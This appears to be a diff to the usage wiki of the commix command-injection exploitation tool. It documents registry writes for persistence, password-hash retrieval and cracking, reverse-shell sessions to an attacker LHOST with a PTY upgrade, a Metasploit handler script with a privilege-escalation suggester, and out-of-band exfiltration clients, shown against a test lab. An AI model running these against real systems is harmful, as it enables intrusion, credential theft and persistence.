@@ -83,7 +83,8 @@ Options:
     --headers=HEADERS   Extra headers (e.g. 'Accept-Language: fr\nETag: 123').
     --auth-file=AUTH..  HTTP authentication PEM cert/private key file.
     --hpp               Use HTTP parameter pollution method.
-    --proxy=PROXY       Use a proxy to connect to the target URL.
+    --proxy=PROXY       Use a proxy to connect to the target URL
+                        ('(http|https|socks4|socks5)://address:port').
     --tor               Use the Tor network.
     --tor-port=TOR_P..  Set Tor proxy port (Default: 8118).
     --tor-type=TOR_T..  Set Tor proxy type (HTTP (default), SOCKS4 or SOCKS5).
@@ -148,6 +149,19 @@ Options:
     --file-read=FILE..  Read a file from the target host.
     --file-write=FIL..  Write to a file on the target host.
     --file-dest=FILE..  Host's absolute filepath to write to.
+    --common-files      Check for common files on the target host.
+
+  Registry access:
+    These options can be used to access the Windows registry on the target
+    host.
+
+    --reg-read          Read a Windows registry key value.
+    --reg-add           Write a Windows registry key value.
+    --reg-del           Delete a Windows registry key (value).
+    --reg-key=REG_KEY   Windows registry key (e.g. 'HKLM\Software\Foo').
+    --reg-value=REG_..  Windows registry key value name.
+    --reg-data=REG_D..  Windows registry key value data.
+    --reg-type=REG_T..  Windows registry key value type (Default: 'REG_SZ').
 
   Modules:
     These options can be used increase the detection and/or injection
@@ -174,7 +188,8 @@ Options:
     --param-filter=P..  Select testable parameter(s) by place (e.g. 'POST').
     --suffix=SUFFIX     Injection payload suffix string.
     --prefix=PREFIX     Injection payload prefix string.
-    --technique=TECH    Specify injection technique(s) to use.
+    --technique=TECH    Specify injection technique(s) to use (Default:
+                        'rbtf').
     --type=TYPE         Specify injection type(s) to use.
     --eval=LANG         Test for code injection (e.g. 'php').
     --skip-technique..  Specify injection technique(s) to skip.
@@ -190,23 +205,25 @@ Options:
                         ('http' or 'https').
     --oob-poll=OOB_P..  Seconds between out-of-band server polls (Default: 5).
     --oob-timeout=OO..  Seconds to wait for an interaction (Default: 15).
-    --maxlen=MAXLEN     Set the max length of output for the techniques that
-                        retrieve it one character at a time (Default: 10000
-                        chars).
+    --maxlen=MAXLEN     Set the max length of character-by-character output
+                        (Default: 10000 chars).
     --time-sec=TIMESEC  Seconds to delay the OS response.
     --tmp-path=TMP_P..  Set the absolute path of web server's temp directory.
     --web-root=WEB_R..  Set the web server document root directory (e.g.
                         '/var/www').
-    --interpreter=IN..  Construct detection and exploitation payloads using an
-                        alternative interpreter (e.g. 'Python') instead of
-                        native OS shell syntax.
+    --interpreter=IN..  Specify an alternative interpreter to build payloads
+                        with (e.g. 'Python').
     --os-cmd=OS_CMD     Execute a single operating system command.
     --os-shell          Prompt for a command shell.
+    --pty               Upgrade a built-in-handler reverse/bind TCP session to
+                        a full interactive PTY (Unix target only).
     --os=OS             Force back-end operating system (e.g. 'Windows' or
                         'Unix-like').
     --proof             Prove exploitation of the detected injection point(s).
     --tamper=TAMPER     Use given script(s) for tampering injection data.
     --msf-path=MSF_P..  Set a local path where metasploit is installed.
+    --priv-esc          Suggest local privilege-escalation exploits as soon as
+                        a Meterpreter session opens.
 
   Detection:
     These options can be used to customize the detection phase.
@@ -222,6 +239,7 @@ Options:
                         true.
     --mine-params       Mine for hidden (unlinked) parameters to test.
     --mine-endpoints    Mine for endpoints named in the scripts a page loads.
+    --jwt               Check the request's JSON Web Token and test its 'kid'.
     --skip-calc         Skip the mathematic calculation during the detection
                         phase.
     --skip-subst        Confirm the time-based technique with a plain,
@@ -241,6 +259,8 @@ Options:
     --alert=ALERT       Run host OS command(s) when injection point is found.
     --no-logging        Disable logging to a file.
     --purge             Safely remove all content from commix data directory.
+    --cleanup           Remove what this run itself wrote to the target ('--
+                        file-write', '--reg-add'), right after writing it.
     --unstable          Adjust options for unstable connections.
     --skip-waf          Skip heuristic detection of WAF/IPS protection.
     --offline           Work in offline mode.
@@ -369,6 +389,12 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Read and display contents of a target file](#read-and-display-contents-of-a-target-file)
   - [Write arbitrary content to a target file](#write-arbitrary-content-to-a-target-file)
   - [Set absolute target path for file write or upload](#set-absolute-target-path-for-file-write-or-upload)
+  - [Check for common files on the target](#check-for-common-files-on-the-target)
+- [Registry Access options](#registry-access-options)
+  - [Read a Windows registry key value](#read-a-windows-registry-key-value)
+  - [Write a Windows registry key value](#write-a-windows-registry-key-value)
+  - [Delete a Windows registry key, or a single value of it](#delete-a-windows-registry-key-or-a-single-value-of-it)
+  - [Registry key, value, data and type](#registry-key-value-data-and-type)
 - [Modules](#modules)
   - [Activate the `shellshock` injection module](#activate-the-shellshock-injection-module)
 - [Optimization options](#optimization-options)
@@ -392,12 +418,15 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Set delay duration](#set-delay-duration)
   - [Set web server temporary directory path for file uploads](#set-web-server-temporary-directory-path-for-file-uploads)
   - [Set web server document root directory for file operations](#set-web-server-document-root-directory-for-file-operations)
+  - [Choosing a document root when none is given](#choosing-a-document-root-when-none-is-given)
   - [Use an alternative interpreter for payloads](#use-an-alternative-interpreter-for-payloads)
   - [Execute a single OS command on the target and show output](#execute-a-single-os-command-on-the-target-and-show-output)
   - [Prompt for an interactive command shell](#prompt-for-an-interactive-command-shell)
+  - [Upgrade a reverse/bind shell to a full PTY](#upgrade-a-reversebind-shell-to-a-full-pty)
   - [Force OS detection to Windows or Unix/Linux for tailored payloads](#force-os-detection-to-windows-or-unixlinux-for-tailored-payloads)
   - [Prove exploitation of the injection point(s) found](#prove-exploitation-of-the-injection-points-found)
   - [Specify MSF installation path](#specify-msf-installation-path)
+  - [Suggest local privilege-escalation exploits](#suggest-local-privilege-escalation-exploits)
   - [Use an out-of-band channel](#use-an-out-of-band-channel)
   - [Self-hosted out-of-band server](#self-hosted-out-of-band-server)
   - [Out-of-band server authentication token](#out-of-band-server-authentication-token)
@@ -410,6 +439,7 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Say what a true answer looks like](#say-what-a-true-answer-looks-like)
   - [Mine for hidden parameters](#mine-for-hidden-parameters)
   - [Mine for endpoints named in the scripts a page loads](#mine-for-endpoints-named-in-the-scripts-a-page-loads)
+  - [Audit the request's JSON Web Token](#audit-the-requests-json-web-token)
   - [Skip the mathematic calculation during the detection phase](#skip-the-mathematic-calculation-during-the-detection-phase)
   - [Confirm the time-based technique with a plain, uncomputed delay](#confirm-the-time-based-technique-with-a-plain-uncomputed-delay)
   - [Skip parameters with empty values during injection tests](#skip-parameters-with-empty-values-during-injection-tests)
@@ -425,6 +455,7 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Alert on successful injection detection](#alert-on-successful-injection-detection)
   - [Disable file logging](#disable-file-logging)
   - [Safely remove all data directory content](#safely-remove-all-data-directory-content)
+  - [Remove what this run wrote to the target](#remove-what-this-run-wrote-to-the-target)
   - [Adjust options for unstable connections](#adjust-options-for-unstable-connections)
   - [Skip heuristic WAF/IPS detection](#skip-heuristic-wafips-detection)
   - [Run in offline mode](#run-in-offline-mode)
@@ -574,8 +605,10 @@ This option allows you to load a previously saved session from a `.sqlite` file.
 > - Use `--ignore-session` if you want to temporarily skip loading a session without deleting it.
 > - A resumed finding replays the payload that was stored, so the values that payload was built
 >   around - the document root, the temporary directory, the interpreter and the delay - are the
->   stored ones. Passing a different `--web-root`, `--tmp-path`, `--interpreter` or `--time-sec`
->   is reported rather than silently applied; `--flush-session` re-tests with the new values.
+>   stored ones. Passing a different `--tmp-path`, `--interpreter` or `--time-sec` is reported rather
+>   than silently applied; `--flush-session` re-tests with the new values. A different `--web-root` is
+>   the one exception: the stored file-based finding is dropped and re-detected fresh against it
+>   instead, since replaying the old payload as is would write to both directories at once.
 
 ```bash
 python commix.py -s session_data.sqlite
@@ -1525,7 +1558,8 @@ Option: `--param-encoding=ENCODING`
 Some applications carry a parameter's value written in something rather than as it stands - Base64 in an identifier, hex in a token - and decode it before the value reaches whatever runs it. This option says so, naming the encoding for the parameters that use one, or one encoding for every parameter tested. The value is read back as what it stands for, the payload goes into that, and the whole value is written out again the way it arrived - alphabet, padding and all - so what the target receives is a value it recognises.
 
 > [!NOTE]
-> - The encodings are `base64`, `base64-safe` (the URL and filename alphabet of RFC 4648, written without padding) and `hex`.
+> - The encodings are `base64`, `base64-safe` (the URL and filename alphabet of RFC 4648, written without padding), `hex` and `jwt-kid`.
+> - `jwt-kid` is for a parameter carrying a JSON Web Token: what it stands for is the token's `kid` field, and writing it out again rebuilds the token around the new value with its claims and signature left exactly as they arrived. [`--jwt`](https://github.com/commixproject/commix/wiki/Usage#audit-the-requests-json-web-token) sets this up on its own where it finds a token that names one, so it rarely has to be asked for by hand.
 > - Where nothing is named, a value that is written in one of these is recognised on its own and you are asked whether to keep it that way.
 > - A value that does not decode as the named encoding ends the run rather than being sent as something the target cannot read.
 
@@ -2385,20 +2419,29 @@ Retrieve all possible information from the target, including users, privileges, 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --all 
 ```
 
-**PoC (verified against `http://localhost:8081`):** every enumeration check runs in one pass - user, privileges of every account, and password hashes among them:
+**PoC (verified against `http://localhost:8081`):** every check runs in one pass - the environment, the operating system, the account the commands run as, the hostname, then every account and what each one can do. Trimmed to the shape of it; the accounts run to 21 here:
 ```text
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
+Operating system: 'Linux Ubuntu 14.04 x86_64'
 Current user: 'www-data'
+Hostname: 'b43fb2270d15'
 Current user has elevated privileges: False
+Operating system users [21]:
+[*] 'root'
+[*] 'www-data'
+[*] 'mysql'
 Operating system users' privileges [21]:
-+----------+-----+------------------+------------+
-| Username | UID | Home Directory   | Privileged |
-+----------+-----+------------------+------------+
-| root     | 0   | /root            | True       |
-| ...      | ... | ...              | ...        |
-| mysql    | 102 | /nonexistent     | False      |
-+----------+-----+------------------+------------+
-[warning] Unable to retrieve the password hashes for the operating system users.
++----------+-------+------------------+------------+
+| Username | UID   | Home Directory   | Privileged |
++----------+-------+------------------+------------+
+| root     | 0     | /root            | True       |
+| daemon   | 1     | /usr/sbin        | False      |
+| www-data | 33    | /var/www         | False      |
++----------+-------+------------------+------------+
 ```
+
+The password hashes are part of the same pass, and are the one check that comes back empty here - `/etc/shadow` is not readable by `www-data`, which is the correct answer rather than a failure. [`--passwords`](https://github.com/commixproject/commix/wiki/Usage#attempt-to-retrieve-password-hashes) shows what it looks like where they can be read.
 
 ### Retrieve current username
 Switch: `--current-user`
@@ -2488,34 +2531,55 @@ This option retrieves a list of user accounts configured on the target system, u
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --users 
 ```
 
-**PoC (verified against `http://localhost:8081`):** trimmed to a few of the accounts read back from `/etc/passwd`:
+**PoC (verified against `http://localhost:8081`):** trimmed to a few of the 21 accounts read back from `/etc/passwd`:
 ```text
-+----------+
-| Username |
-+----------+
-| proxy    |
-| www-data |
-| backup   |
-| nobody   |
-| syslog   |
-| mysql    |
-+----------+
+[info] Fetching the operating system users.
+Operating system users [21]:
+[*] 'root'
+[*] 'proxy'
+[*] 'www-data'
+[*] 'backup'
+[*] 'nobody'
+[*] 'syslog'
+[*] 'mysql'
 ```
 
 ### Attempt to retrieve password hashes
 Switch: `--passwords`
 
-This option attempts to retrieve password hashes from the target system for offline cracking or analysis.
+This option attempts to retrieve password hashes from the target system. Where it finds any (MD5-crypt `$1$`, or SHA-256/512-crypt `$5$`/`$6$` - what a modern `/etc/shadow` actually holds), it offers a dictionary-based attack against them automatically, prompted the same way every time: store to a file first, then (by default) crack, pick a dictionary, optionally add common suffixes, then try every word against every hash of a format it can compute. A hash in a format it recognizes but cannot crack in pure Python (bcrypt, yescrypt) is named along with the `hashcat -m` mode suited to it, rather than silently skipped.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --passwords 
 ```
 
-**PoC (verified against `http://localhost:8081`):** this target's shadow file is not readable by `www-data`, which is itself a real (negative) result:
+On the testbed as it ships, this comes back empty - `/etc/shadow` is `0640 root:shadow` and the commands run as `www-data`, so the answer is that the hashes are out of reach, which is the correct result rather than a failure.
+
+**PoC of the cracking flow (verified against `http://localhost:8081`):** a test account with a weak password was added and the shadow file made temporarily readable for this one demonstration, then both were reverted immediately after:
 ```text
 [info] Fetching the operating system users' password hashes.
-[warning] Unable to retrieve the password hashes for the operating system users.
+Operating system user password hashes [1]:
+[*] admin [1]:
+    password hash: $6$wikidemo$PfveG.LUrHzEgWezm4PFd23xgu2JIG7lDuastZKypi7FsbjwEjJRx1AqAAlcF8.AOjegJWj2dXgTPz1RLwyus1
+Do you want to store hashes to a temporary file for eventual further processing with other tools? [y/N] N
+Do you want to crack them via a dictionary-based attack? [Y/n] Y
+[info] Using hash method 'sha512_crypt'.
+What dictionary do you want to use?
+[1] Default dictionary file '.../data/txt/default_passwords.txt' (press Enter)
+[2] Custom dictionary file
+1
+Do you want to use common password suffixes? (slow!) [y/N] N
+[info] Starting dictionary-based cracking ('sha512_crypt').
+[info] Cracked password 'admin' for user 'admin'.
+[info] Cracked 1 password:
+[*] admin [1]:
+    password hash: $6$wikidemo$PfveG.LUrHzEgWezm4PFd23xgu2JIG7lDuastZKypi7FsbjwEjJRx1AqAAlcF8.AOjegJWj2dXgTPz1RLwyus1
+    clear-text password: admin
 ```
+
+> [!NOTE]
+> - Cracking tries only the formats it can compute in pure Python (MD5-crypt, SHA-256/512-crypt). A format it recognizes but cannot try - bcrypt, yescrypt - is named along with the dedicated tool mode suited to it, not silently dropped.
+> - On a bulk scan (multiple targets) the crack prompt defaults to **N** instead of **Y** - a dictionary attack repeated unattended over every target in a list is a cost worth asking about, not assuming.
 
 ### Retrieve detailed privilege information
 Switch: `--privileges`
@@ -2526,8 +2590,10 @@ This option retrieves detailed privilege information of the current user or othe
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --privileges 
 ```
 
-**PoC (verified against `http://localhost:8081`):** trimmed to a few entries:
+**PoC (verified against `http://localhost:8081`):** trimmed to a few of the 21 entries:
 ```text
+[info] Fetching the operating system users' privileges.
+Operating system users' privileges [21]:
 +----------+-------+------------------+------------+
 | Username | UID   | Home Directory   | Privileged |
 +----------+-------+------------------+------------+
@@ -2619,6 +2685,98 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 [info] The file has been successfully created in remote directory: '/tmp/remote.txt'.
 ```
+
+### Check for common files on the target
+Switch: `--common-files`
+
+This option checks a bundled wordlist of common sensitive paths for existence on the target - configuration files, credential stores, SSH keys, logs - without needing to know or guess a path up front. Unix-style paths are tried on a Unix-like target, drive-letter ones on a Windows target; each line in the wordlist is only ever tried against the OS it is shaped for. A path it finds is one `--file-read` away.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --common-files
+```
+
+**PoC (verified against `http://localhost:8081`):**
+```text
+[info] Checking for 22 common files on the target.
+[info] Found 10 common files on the target:
+[*] '/etc/passwd'
+[*] '/etc/shadow'
+[*] '/etc/group'
+[*] '/etc/hosts'
+[*] '/etc/hostname'
+[*] '/etc/resolv.conf'
+[*] '/etc/sudoers'
+[*] '/etc/crontab'
+[*] '/etc/apache2/apache2.conf'
+[*] '/proc/self/environ'
+```
+
+---
+
+# Registry Access options
+
+These options read, write or delete a value in the Windows registry on the target host, through `reg.exe`. They need nothing but command execution - no filesystem path has to be known or guessed, which makes them reachable even where `--file-read`/`--file-write` are not. They apply to a Windows target only; against anything else commix reports as much and skips them, the same way `--ps-version` does.
+
+### Read a Windows registry key value
+Switch: `--reg-read`
+
+This option reads back the value named with `--reg-value`, out of the key named with `--reg-key`, through `reg query`. It is often the quickest way to pull a secret that never touches the filesystem at all - an autologon password, a saved VNC password, a service's `ImagePath` - all through one command, with no web-root path needed.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"  \
+--reg-read --reg-key="HKLM\Software\Foo" --reg-value="Bar"
+```
+
+**PoC (verified against `http://localhost:8081`):** this target is POSIX, not Windows, so the registry stage is reached and skipped rather than run - this is the same fallback `--ps-version` shows against a target with no PowerShell:
+```text
+[info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
+[warning] The registry access options only apply to a Windows target, so they are skipped here.
+```
+
+Against a Windows target, commix sends `reg query "HKLM\Software\Foo" /v "Bar"` and reads the value's data back off the line it shares with its type:
+```text
+[info] Fetching the registry value 'Bar' of the key 'HKLM\Software\Foo'.
+Registry value: 'some value here'
+```
+
+### Write a Windows registry key value
+Switch: `--reg-add`
+
+This option writes the value named with `--reg-value` into the key named with `--reg-key`, with the data from `--reg-data` and the type from `--reg-type` (default `REG_SZ`), through `reg add ... /f`. It is a persistence/privesc primitive that needs no file write at all - a `Run` key for persistence, or `AlwaysInstallElevated` ahead of pushing an MSI.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"  \
+--reg-add --reg-key="HKCU\Software\Foo" --reg-value="Bar" --reg-data="hello" --reg-type="REG_SZ"
+```
+
+Against a Windows target, commix sends `reg add "HKCU\Software\Foo" /v "Bar" /t REG_SZ /d "hello" /f` and reports success off `reg.exe`'s own confirmation line:
+```text
+[info] Attempting to write the registry value 'Bar' of the key 'HKCU\Software\Foo'.
+The registry value 'Bar' has been successfully written to the key 'HKCU\Software\Foo'.
+```
+
+### Delete a Windows registry key, or a single value of it
+Switch: `--reg-del`
+
+This option deletes the key named with `--reg-key`, through `reg delete ... /f`. Adding `--reg-value` narrows that to deleting just the one value, leaving the rest of the key standing.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"  \
+--reg-del --reg-key="HKCU\Software\Foo"
+```
+
+Against a Windows target, commix sends `reg delete "HKCU\Software\Foo" /f` for the key as a whole, or `reg delete "HKCU\Software\Foo" /v "Bar" /f` when `--reg-value="Bar"` is also given.
+
+> [!NOTE]
+> - `--reg-read`, `--reg-add` and `--reg-del` cannot be combined - pick one action per run.
+> - `--reg-key` is required by all three; `--reg-value` is required by `--reg-read` and `--reg-add`, and optional for `--reg-del`; `--reg-data` is required by, and only accepted with, `--reg-add`.
+
+### Registry key, value, data and type
+Options: `--reg-key=REG_KEY`, `--reg-value=REG_VALUE`, `--reg-data=REG_DATA`, `--reg-type=REG_TYPE`
+
+`--reg-key` names the key (e.g. `HKLM\Software\Foo`), `--reg-value` the value under it, `--reg-data` the data `--reg-add` writes, and `--reg-type` the kind of value it writes it as - one of `REG_SZ` (the default), `REG_EXPAND_SZ`, `REG_DWORD`, `REG_QWORD`, `REG_BINARY`, `REG_MULTI_SZ` or `REG_NONE`.
 
 ---
 
@@ -3266,13 +3424,16 @@ This option defines the web server's document root directory to assist with file
 >   `lighttpd` are each known by the one they use, on the operating system that was identified. Name
 >   this option where the target keeps its own somewhere else.
 > - A stored finding names the document root it was found with, and that path is written into the
->   payload itself. Resuming it with a different `--web-root` therefore cannot honour the new one:
->   commix says which root the stored finding uses and replays it with that, rather than leaving the
->   value given now to look as though it were in use. Use `--flush-session` to test the new one.
->   The same holds for [`--tmp-path`](https://github.com/commixproject/commix/wiki/Usage#set-web-server-temporary-directory-path-for-file-uploads),
+>   payload itself. Resuming it with a different `--web-root` cannot honour the new one by replaying
+>   that payload as is - it would write to the old directory and the new one in the same request. So
+>   commix drops the stored file-based finding instead and detects it again fresh, against the
+>   directory just given.
+> - [`--tmp-path`](https://github.com/commixproject/commix/wiki/Usage#set-web-server-temporary-directory-path-for-file-uploads),
 >   [`--interpreter`](https://github.com/commixproject/commix/wiki/Usage#use-an-alternative-interpreter-for-payloads)
->   and [`--time-sec`](https://github.com/commixproject/commix/wiki/Usage#set-delay-duration),
->   which a stored payload is built around in the same way.
+>   and [`--time-sec`](https://github.com/commixproject/commix/wiki/Usage#set-delay-duration) are each
+>   a stored payload is built around the same way, but are not re-detected on a conflict - commix says
+>   which value the stored finding uses and replays it with that, rather than leaving the value given
+>   now to look as though it were in use. Use `--flush-session` to test a new one of these instead.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --web-root="/var/www/html"
@@ -3282,6 +3443,43 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 Due to the provided '--web-root' option, do you want to proceed with the (blind) file-based injection technique? [y/N] N
 [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
+```
+
+**PoC of the stored-session conflict (same target, `--technique=F`):** a first run stores the file-based finding against the real document root. Resuming it with a different `--web-root` drops that finding and detects it again fresh, against the directory just given, instead of silently replaying the old one:
+```text
+[warning] The stored session was found using the document root '/var/www/commix-testbed.com/public_html/', which differs from the '--web-root' value provided now ('/var/www/commix-testbed.com/public_html/__altroot'). Forcing a fresh detection of the file-based technique to use it.
+Do you want to use a random file 'ZBBMWM.txt' to receive the execution output? [Y/n] Y
+[payload] ;echo ZBBMWM >/var/www/commix-testbed.com/public_html/__altroot/ZBBMWM.txt;
+```
+
+### Choosing a document root when none is given
+Where no `--web-root` is named and the recognised web server's own default does not hold up, commix no longer asks for a single directory outright - it works through a short sequence first, each step cheaper than the next:
+
+1. **Checked against the target**, if the document root was already guessed from the server's banner - the guess is tried as is before anything is asked.
+2. **Derived from a leaked path**, if the target's own front page has already printed an absolute file path of its own (a PHP warning, a stack trace, anything matching a generic document-root directory name such as `public_html`, `htdocs`, `www` or `wwwroot`) - the path is cut at that directory and used without asking.
+3. **A four-choice menu**, once neither of the above holds:
+   ```text
+   [1] Common location(s)
+   [2] Custom location(s)
+   [3] Custom directory list file
+   [4] Brute force search
+   ```
+   `[1]` tries a short built-in list of common document roots for the target's operating system (`/var/www/html`, `/var/www`, `C:\inetpub\wwwroot`, and the like). `[2]` reads a comma-separated list typed in on the spot. `[3]` reads one absolute path per line from a file. `[4]` builds every combination of a wider set of root names under common parent directories and tries them in turn. Whichever list is chosen, every candidate directory in it is tried before commix gives up on the document root and falls back to a temporary directory instead - the same fallback [`--failed-tries`](https://github.com/commixproject/commix/wiki/Usage#set-max-number-of-failed-attempts) governs.
+
+[`--answers`](https://github.com/commixproject/commix/wiki/Usage#answer-pre-set-string-to-a-specific-question) matches this menu the same way it matches any other free-text prompt commix shows - by a substring of the question and its options, e.g. `--answers="directory paths=/var/www/html,/srv/www"` for choice `[2]`.
+
+**PoC (verified against `http://localhost:8081`, `--batch`, no `--web-root`):** nothing is leaked and the server's own guess does not hold up, so the menu is shown; `--batch` picks the default, `[1]`. None of the ten common locations are writable on this particular target, so every one of them is tried before the existing `/tmp/` fallback takes over - the file-based point is still confirmed:
+```text
+[warning] Unable to automatically retrieve the web server document root.
+What do you want to use for the writable directory?
+[1] Common location(s) ('/var/www/html/', '/var/www/localhost/public_html/', '/var/www/localhost/', ..., 10 total) (default)
+[2] Custom location(s)
+[3] Custom directory list file
+[4] Brute force search
+> 1
+[info] Attempting to create a file in common location(s) for execution output.
+Unable to write to any common location(s) directory. Do you want to use '/tmp/' instead? [Y/n] Y
+[info] GET parameter 'addr' appears to be injectable via file-based blind command injection technique.
 ```
 
 ### Use an alternative interpreter for payloads
@@ -3361,6 +3559,46 @@ Command Shell (type '?' for help)
 [info] Selected (default) mode: 'os_shell'.
 commix(os_shell) >
 ```
+
+### Upgrade a reverse/bind shell to a full PTY
+Switch: `--pty`
+
+> [!IMPORTANT]
+> `--pty` does nothing by itself in `os_shell` mode - `os_shell` sends each command as its own HTTP request through the injection point, with no persistent connection to upgrade. It only applies once you switch to **`reverse_tcp` or `bind_tcp` mode** and the **built-in handler** (not Metasploit, not an external `nc`) catches that session. Adding `--pty` alongside `--os-shell` on the command line is not enough on its own - see the walkthrough below for the commands that actually reach it.
+
+This option takes the built-in handler's own reverse/bind TCP relay (a plain, non-Meterpreter shell - netcat, PHP, Perl, Python, Ruby, socat) and upgrades it from a line-buffered pipe into a real interactive terminal. The instant the session opens, commix sends a chain of `python3`/`python` + `pty.spawn('/bin/bash')`/`pty.spawn('/bin/sh')` attempts over the socket (whichever exists on the target wins), then puts the local terminal into raw mode and relays bytes straight through - full job control, tab-completion, command history, and a working `vim`/`less`/`top` on the other end, the same as a direct SSH session.
+
+Because Ctrl-C now reaches the remote shell instead of interrupting commix, **Ctrl-] (telnet's own escape byte)** ends the session and returns to commix. It is Unix-target only - there is no `pty` module on Windows for the upgrade command to use - and it falls back to the plain line-buffered relay (with a warning, not an error) on a Windows target or where this end has no real POSIX terminal to put into raw mode.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-shell --pty
+```
+
+**Reaching it, once `os_shell` opens** (the part that actually matters - everything up to here only carries the switch through to where it is used):
+```text
+commix(os_shell) > use reverse_tcp
+commix(reverse_tcp) > set LHOST 10.10.14.5
+commix(reverse_tcp) > set LPORT 4444
+commix(reverse_tcp) > set payload python
+commix(reverse_tcp/python) > run
+Do you want to use the built-in handler to catch this shell (instead of an external listener)? [y/N] y
+[info] Started reverse TCP handler on 10.10.14.5:4444.
+[info] Session opened (10.10.14.5:4444 -> 203.0.113.9:51514).
+[info] Upgraded to a full PTY ('--pty'). Ctrl-] ends the session and returns here.
+```
+`use bind_tcp` instead of `reverse_tcp` reaches the same upgrade the same way, against `set RHOST`/`set LPORT` on the target's own listener.
+
+**Mechanics verified with a simulated connection** (a real `socket.socketpair()` standing in for the network link, a background thread standing in for the remote shell, a pipe standing in for stdin - no real target was available to type into interactively here):
+```text
+[info] Upgraded to a full PTY ('--pty'). Ctrl-] ends the session and returns here.
+REMOTE SAW UPGRADE CMD: python3 -c "import pty; pty.spawn('/bin/bash')" 2>/dev/null || python3 -c "import pty; pty.spawn('/bin/sh')" 2>/dev/null || python -c "import pty; pty.spawn('/bin/bash')" 2>/dev/null || python -c "import pty; pty.spawn('/bin/sh')" 2>/dev/null
+REMOTE SAW TYPED COMMAND: whoami
+```
+Typed input reached the simulated remote byte-for-byte, its output reached local stdout byte-for-byte, and Ctrl-] cleanly ended the relay thread.
+
+> [!NOTE]
+> - Only the built-in handler's own relay can be upgraded - a Meterpreter session already has its own (better) terminal handling through Metasploit, and an external listener (`nc`) is not commix's connection to upgrade.
+> - The remote shell has no backgrounding of its own: there is one socket, so ending the session with Ctrl-] ends the remote shell too, the same as closing the connection any other way.
 
 ### Force OS detection to Windows or Unix/Linux for tailored payloads
 Option: `--os=OS`
@@ -3477,6 +3715,29 @@ It can be useful for:
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --msf-path="/opt/metasploit-framework"
 ```
 
+### Suggest local privilege-escalation exploits
+Switch: `--priv-esc`
+
+This option applies to a Meterpreter bind or reverse shell (`bind_tcp`/`reverse_tcp`'s `meterpreter/php` and `meterpreter/python` modules, on either transport, and the `web_delivery`-based ones `--os-shell` offers for PHP, Python and Windows). It adds one line to the `.rc` resource file commix already writes for `msfconsole`: `set AutoRunScript post/multi/recon/local_exploit_suggester` - Metasploit's own supported way to run a post module against a handler's session the instant it opens. Without it, the operator has to notice the session, background it, and wire up the suggester by hand; with it, that happens automatically, every session, with nothing typed.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-shell --priv-esc
+```
+
+**The `.rc` file this writes** (`msfvenom` stubbed to show the real code path, since no Metasploit install is available to verify this one live - everything downstream of the file itself is unverified against a real session):
+```text
+use exploit/multi/handler
+set payload php/meterpreter/reverse_tcp
+set lhost 10.10.14.5
+set lport 4444
+set AutoRunScript post/multi/recon/local_exploit_suggester
+exploit
+```
+
+> [!NOTE]
+> - Only meterpreter payloads carry a session Metasploit's post modules can attach to - a plain (non-Meterpreter) bind/reverse shell gets no `AutoRunScript` line, since there is nothing for one to run against.
+> - Confirmed to write the same line for both `bind_tcp` and `reverse_tcp`'s meterpreter payloads - the two generators share this function.
+
 ---
 
 ### Use an out-of-band channel
@@ -3541,9 +3802,15 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 
 Option: `--oob-transport=OOB_TRANSPORT`
 
-This option pins the client the payload uses to reach the out-of-band server, instead of letting commix try them in turn. Accepted values are `curl`, `wget`, `python` and `dns` on Unix-like targets, and `curl`, `dns` and `powershell` on Windows ones.
+This option pins the client the payload uses to reach the out-of-band server, instead of letting commix try them in turn. Accepted values are `curl`, `wget`, `python`, `php`, `ruby`, `openssl` and `dns` on Unix-like targets, and `curl`, `dns` and `powershell` on Windows ones.
 
 It is worth setting when the target's egress is already known: `--oob-transport=dns` skips the HTTP clients on a host that only resolves names, and naming an HTTP client skips the rest of the sweep. With a client pinned, commix draws no conclusion about the others, so it does not report them as unreachable.
+
+> [!NOTE]
+> - `php` and `ruby` are not tried on every boundary of the sweep the way the others are. A boundary does not change whether a target has a client, and a client tried on each one costs a request every time - so they are asked once a boundary is already confirmed, where a target that has none of the usual clients still needs something that carries output back whole rather than a name at a time. Naming one here asks for it outright.
+> - `php` is worth reaching for on exactly the targets this tool is usually pointed at: the application is already running PHP, so the interpreter is often there when `curl`, `wget` and `python` are not. It needs the `php` command-line binary, which is a separate package from the module the web server runs.
+> - `ruby` reaches an HTTPS server without a client in front of it, since `net/http` speaks TLS itself. It is the less likely of the two to be installed on a server, so it is tried after `php`.
